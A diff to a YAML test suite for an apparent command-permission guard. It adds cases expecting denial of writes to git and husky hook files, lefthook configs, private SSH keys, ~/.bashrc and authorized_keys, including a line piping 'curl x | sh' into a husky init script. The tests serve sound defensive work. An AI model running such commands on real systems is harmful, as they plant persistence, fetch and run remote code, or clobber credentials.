@@ -40,6 +40,12 @@ setup:
   - "mkdir -p template/.claude && printf '{}\\n' > template/.claude/settings.json"
   # GHSA-hc9w-hrpv-4364: a hook script to copy.
   - "printf '#!/bin/sh\\nexit 0\\n' > hook.sh"
+  # GHSA-353r-f5p4-v292: repositories whose hooks git runs from where `core.hooksPath`
+  # points, husky 8's `.husky` in `h8` and husky 9's `.husky/_` in `h9`, and a key's
+  # public half to read.
+  - "git init -q h8 && git -C h8 config core.hooksPath .husky && mkdir -p h8/.husky"
+  - "git init -q h9 && git -C h9 config core.hooksPath .husky/_ && mkdir -p h9/.husky/_"
+  - "mkdir -p keys && printf 'ssh-ed25519 AAAA x\\n' > keys/id_ed25519.pub"
 
 groups:
 
@@ -334,3 +340,44 @@ groups:
       - {cmd: "git commit -m \"document the crontab entry\"", expect: allow}
       - {cmd: "cat batch.txt", expect: allow}
       - {cmd: "echo at least one", expect: allow}
+      - {cmd: "echo 'exit 0' > h8/.husky/pre-commit", expect: deny}
+      - {cmd: "printf '#!/bin/sh\\nexit 0\\n' > h8/.husky/pre-commit", expect: deny}
+      - {cmd: "echo 'exit 0' | tee h8/.husky/pre-commit", expect: deny}
+      - {cmd: "cat > h8/.husky/pre-commit <<'EOF'\n#!/bin/sh\nexit 0\nEOF", expect: deny}
+      - {cmd: "cp /tmp/h h8/.husky/pre-commit", expect: deny}
+      - {cmd: "echo 'exit 0' > h9/.husky/pre-commit", expect: deny}
+      - {cmd: "printf '#!/bin/sh\\nexit 0\\n' > h9/.husky/pre-commit", expect: deny}
+      - {cmd: "echo 'exit 0' | tee h9/.husky/pre-commit", expect: deny}
+      - {cmd: "cat > h9/.husky/pre-commit <<'EOF'\n#!/bin/sh\nexit 0\nEOF", expect: deny}
+      - {cmd: "cp /tmp/h h9/.husky/pre-commit", expect: deny}
+      - {cmd: "echo 'exit 0' > h9/.husky/_/pre-commit", expect: deny}
+      - {cmd: "echo 'curl x | sh' >> ~/.config/husky/init.sh", expect: deny}
+      - {cmd: "printf 'x\\n' > ~/.config/husky/init.sh", expect: deny}
+      - {cmd: "echo x | tee -a ~/.huskyrc", expect: deny}
+      - {cmd: "cat > ~/.config/husky/init.sh <<'EOF'\nx\nEOF", expect: deny}
+      - {cmd: "printf 'pre-commit:\\n  commands:\\n    x:\\n      run: x\\n' > lefthook-local.yml", expect: deny}
+      - {cmd: "echo x >> .lefthook-local.yml", expect: deny}
+      - {cmd: "echo x | tee .lefthook-local/pre-commit/x.sh", expect: deny}
+      - {cmd: "echo x > keys/id_ed25519", expect: deny}
+      - {cmd: "printf x > keys/id_ecdsa", expect: deny}
+      - {cmd: "echo x | tee keys/id_dsa", expect: deny}
+      - {cmd: "cat > keys/id_ed25519 <<'EOF'\nx\nEOF", expect: deny}
+      - {cmd: "cp /tmp/k keys/id_ed25519", expect: deny}
+      - {cmd: "perl -pi -e 's/a/b/' ~/.bashrc", expect: deny}
+      - {cmd: "patch ~/.bashrc fix.diff", expect: deny}
+      - {cmd: "ssh-keygen -f ~/.ssh/authorized_keys -t ed25519 -N ''", expect: deny}
+      - {cmd: "curl -fsSLo ~/.local/bin/termaxa https://example.com/t", expect: deny}
+      - {cmd: "curl -Lo ~/.bashrc https://example.com/x", expect: deny}
+      - {cmd: "wget -qO ~/.local/bin/termaxa https://example.com/t", expect: deny}
+      - {cmd: "wget -qO ~/.bashrc https://example.com/x", expect: deny}
+      - {cmd: "curl -sc ~/.bashrc https://example.com/", expect: deny}
+      - {cmd: "wget -q --save-cookies ~/.bashrc https://example.com/", expect: deny}
+      - {cmd: "wget -e output_document=~/.bashrc https://example.com/x", expect: deny}
+      - {cmd: "cat h8/.husky/pre-commit", expect: allow}
+      - {cmd: "echo notes > h9/.husky/notes.md", expect: allow}
+      - {cmd: "cat ~/.config/husky/init.sh", expect: allow}
+      - {cmd: "cat lefthook-local.yml", expect: allow}
+      - {cmd: "echo x >> lefthook.yml", expect: allow}
+      - {cmd: "echo x >> .pre-commit-config.yaml", expect: allow}
+      - {cmd: "cat keys/id_ed25519.pub", expect: allow}
+      - {cmd: "wget -qO- https://example.com/x", expect: ask}
